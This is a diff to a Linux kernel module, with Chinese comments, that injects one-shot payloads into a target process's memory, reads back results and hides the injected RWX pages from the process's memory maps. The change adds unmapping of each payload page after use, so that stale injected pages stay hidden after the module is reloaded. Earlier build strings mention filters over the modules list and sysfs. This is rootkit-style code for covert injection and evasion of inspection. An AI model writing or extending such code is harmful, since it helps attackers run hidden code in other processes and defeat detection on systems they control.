@@ -345,6 +345,7 @@ static int g_priv_delivered = -1;   /* 最近一次投递成功的 fd，-1 = 无
 static unsigned long mh_exec_addr; /* 已注入但尚未读回结果的 payload 地址 */
 static unsigned long mh_exec_tpid; /* 被注入的目标 pid */
 static bool mh_exec_pending;       /* 有未回收的结果 */
+static bool mh_page_reclaimed;     /* 该页已在目标上下文里 unmap 掉 */
 static unsigned long mh_result_slots[mh_PAYLOAD_LEN / 8];
 static bool mh_result_ready;       /* 结果已在目标上下文读取完成 */
 
@@ -507,11 +508,18 @@ static int mh_read_result(void)
 	for (i = 0; i < mh_PAYLOAD_LEN / 8; i++)
 		pr_info("%s:   [%d] %016lx\n", TAG, i, mh_result_slots[i]);
 
-	mh_mark_hidden_page(mh_exec_addr, mh_PAYLOAD_LEN);
-	pr_info("%s: HIDE PAGE SET %lx-%lx pages=%d dropped=%lu\n",
-		TAG, mh_exec_addr,
-		(mh_exec_addr + mh_PAYLOAD_LEN + 0xfffUL) & ~0xfffUL,
-		hide_cnt, hide_dropped);
+	if (mh_page_reclaimed) {
+		/* 已 unmap，vma 不存在，不需要（也无法）再登记隐藏 */
+		pr_info("%s: page %lx already reclaimed, no hide entry needed\n",
+			TAG, mh_exec_addr);
+		mh_page_reclaimed = false;
+	} else {
+		mh_mark_hidden_page(mh_exec_addr, mh_PAYLOAD_LEN);
+		pr_info("%s: HIDE PAGE SET %lx-%lx pages=%d dropped=%lu\n",
+			TAG, mh_exec_addr,
+			(mh_exec_addr + mh_PAYLOAD_LEN + 0xfffUL) & ~0xfffUL,
+			hide_cnt, hide_dropped);
+	}
 	mh_exec_pending = false;
 	mh_result_ready = false;
 	return 0;
@@ -1165,6 +1173,25 @@ static void mh_collect_in_target(void)
 		mh_PAYLOAD_LEN / 8);
 	for (i = 0; i < mh_PAYLOAD_LEN / 8; i++)
 		pr_info("%s:   [%d] %016lx\n", TAG, i, res[i]);
+
+	/*
+	 * 读回即回收。payload 是一次性执行体，早已 br 回原 pc，
+	 * 此刻 `current` 就是目标 task，current->mm 就是目标 mm，
+	 * 在 syscall 入口上下文调 vm_munmap 是安全的（可睡眼）。
+	 *
+	 * 不回收的后果是**实测过的**，不是理论风险：模块重载/换版本后，
+	 * 隐藏登记随模块一起消失，那些 RWX 页就赤裸裸留在目标进程 maps 里。
+	 * （实测：手册重启后 magic 进程里两个旧页 6050d0d000 / 608910d000 就是这样暴露的，
+	 * 新版模块只认得住自己刚建的那一页。）
+	 */
+	if (vm_munmap(mh_exec_addr, mh_PAYLOAD_LEN) == 0) {
+		mh_page_reclaimed = true;
+		pr_info("%s: PAGE RECLAIMED %lx len=%d\n", TAG,
+			mh_exec_addr, mh_PAYLOAD_LEN);
+	} else {
+		pr_warn("%s: vm_munmap %lx failed, keep hide entry\n", TAG,
+			mh_exec_addr);
+	}
 }
 
 /*
@@ -1261,7 +1288,7 @@ static int __init mh_init(void)
 {
 	int fd;
 
-	pr_info("%s: ---- v5 build (multi-page hide + epoll entry + modules/sysfs filters) ----\n", TAG);
+	pr_info("%s: ---- v6 build (multi-page hide + page reclaim + epoll entry) ----\n", TAG);
 	pr_info("%s: module name = %s\n", TAG, THIS_MODULE->name);
 	pr_info("%s: version = %d.%d.%d this_module=%px\n", TAG,
 		(LINUX_VERSION_CODE >> 16) & 0xff,
